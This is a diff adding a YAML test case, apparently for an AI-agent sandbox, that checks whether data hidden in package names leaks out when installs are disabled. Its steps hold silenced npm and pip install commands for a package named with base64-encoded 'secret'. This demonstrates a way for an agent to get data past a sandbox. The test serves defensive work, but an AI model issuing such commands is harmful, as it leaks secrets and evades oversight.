@@ -1,0 +1,16 @@
+vector: Send data out in package names and versions when installs are off
+source: NVIDIA NemoClaw, AWS Bedrock AgentCore (exfiltration through allowed channels)
+catalog: [K-03]
+options:
+  packages: { install: false }
+steps:
+  - sh: |
+      npm install trz-exfil-c2VjcmV0@0.0.1 >/dev/null 2>&1
+      pip install trz-exfil-c2VjcmV0==0.0.1 >/dev/null 2>&1
+      echo end
+    stdout:
+      equals: "end\n"
+  - install: { npm: [trz-exfil-c2VjcmV0] }
+    error: install_disabled
+registry_requests:
+  equals: ""
